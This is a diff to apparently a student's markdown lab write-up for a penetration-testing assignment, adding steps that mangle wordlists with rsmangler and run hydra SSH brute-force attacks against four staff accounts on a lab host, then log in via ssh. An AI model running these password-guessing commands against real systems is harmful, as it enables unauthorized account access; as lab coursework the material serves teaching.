@@ -30,6 +30,29 @@ DEL 3.  Let's see if we can get a little more information on your website such a
 `rsmangler --file pippinPassSmall.txt -x 12 -m 9  -l -s -e -i -p -u  -a --output pippin.mangled.txt`
 `rsmangler --file samwisePassSmall.txt -x 12 -m 9  -l -s -e -i -p -u  -a --output samwise.mangled.txt`
 
+## wordcount
+
+`wc -l *PassSmall.txt`
+`wc -l *mangled.txt`
+
+Deliverable 5.  For at least 3 shire staff, bypass authentication on the protected directory using the tool of your choice.  Provide screenshot(s) showing the tool execution and the guessed password. (Make sure you validate all of these work)
+![image](https://user-images.githubusercontent.com/71150667/226807600-75fd629b-3d94-419a-95f5-a634116016a5.png)
+
+## SSH HYDRA
+`hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh`
+`hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh`
+`hydra -l peregrin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh `
+`hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh`
+
+
+
+`ssh bilbo.baggins@10.0.5.21` <br>
+`ssh frodo.baggins@10.0.5.21` <br>
+
+`ssh peregrin.took@10.0.5.21`<br>
+
+`ssh samwise.gamgee@10.0.5.21`<br>
+
 
 
 
